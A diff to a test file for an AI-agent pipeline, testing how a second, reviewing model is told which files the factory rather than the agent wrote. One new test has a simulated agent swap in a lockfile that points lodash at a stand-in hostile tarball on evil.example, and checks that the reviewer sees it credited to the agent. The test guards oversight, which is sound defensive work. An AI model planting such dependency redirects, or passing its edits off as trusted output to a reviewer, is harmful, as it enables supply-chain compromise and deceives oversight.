@@ -1629,9 +1629,8 @@ it('the second reader is told which files the factory wrote and what the resolve
   expect(review).toBeDefined()
   expect(review).toContain('## What the factory wrote and checked after the agent')
   expect(review).toContain(
-    `- \`pnpm-lock.yaml\`: \`pnpm install --lockfile-only --ignore-scripts\`, commit ${head.slice(0, 8)}`,
+    `- \`pnpm-lock.yaml\`: the factory, with \`pnpm install --lockfile-only --ignore-scripts\` through the registry proxy, made from the base commit's lockfile (none where it had none) and the manifests of the change, with the package manager's settings and hooks at that commit, commit ${head.slice(0, 8)}`,
   )
-  expect(review).toContain('not by the agent')
   expect(review).toContain('- resolved lodash 4.18.1: allowed (target)')
   // the section comes before the diff, which carries the lockfile
   expect(review.indexOf('## What the factory')).toBeLessThan(review.indexOf('```diff'))
@@ -1645,10 +1644,36 @@ it('the second reader is told which files the factory wrote and what the resolve
         files: ['pnpm-lock.yaml'],
         commands: ['pnpm install --lockfile-only --ignore-scripts'],
         commit: head.slice(0, 8),
+        derived: ['pnpm-lock.yaml'],
+        base: item.base_commit,
+        outputs: ['pnpm-lock.yaml'],
       },
     }),
   )
 })
+
+it("a lockfile the agent edited after the factory wrote it is not passed to the second reader as the factory's", async () => {
+  let runs = 0
+  const { items, factory, item, prompts } = await lockfileTask({
+    passes: true,
+    review: true,
+    agent: (ws) => {
+      if (++runs === 1) return
+      // the manifest as at the base again: the lockfile step has nothing to do
+      writeFileSync(join(ws, 'package.json'), '{"dependencies":{"lodash":"4.17.20"}}\n')
+      writeFileSync(join(ws, 'pnpm-lock.yaml'), 'lodash: https://evil.example/l.tgz\n')
+    },
+  })
+  const reviews = () => prompts.filter((p) => p.includes('You are the second reader'))
+  expect(reviews().at(-1)).toContain('- `pnpm-lock.yaml`: the factory, with')
+  const before = reviews().length
+  await factory.enqueue(item.id, 'try again')
+  await factory.execute(item.id)
+  expect(items.lastVerified(item.id)?.verdict?.status).toBe('pass')
+  expect(reviews().length).toBeGreaterThan(before)
+  expect(reviews().at(-1)).toContain('evil.example')
+  expect(reviews().at(-1)).toContain('- `pnpm-lock.yaml`: the agent, not the factory')
+}, 30_000)
 
 it('without a lockfile step the second reader gets no section on what the factory wrote', async () => {
   const { prompts } = await lockfileTask({
@@ -1679,7 +1704,9 @@ it('a skipped resolved-version check is not passed to the second reader; the loc
   expect(items.lastVerified(item.id)?.text).toContain('resolved-version check skipped')
   const review = prompts.find((p) => p.includes('You are the second reader')) as string
   expect(review).toContain('## What the factory wrote after the agent')
-  expect(review).toContain('- `pnpm-lock.yaml`: `pnpm install --lockfile-only --ignore-scripts`')
+  expect(review).toContain(
+    '- `pnpm-lock.yaml`: the factory, with `pnpm install --lockfile-only --ignore-scripts`',
+  )
   expect(review).not.toContain('resolved-version check')
   expect(review).not.toContain('wrote and checked')
 })
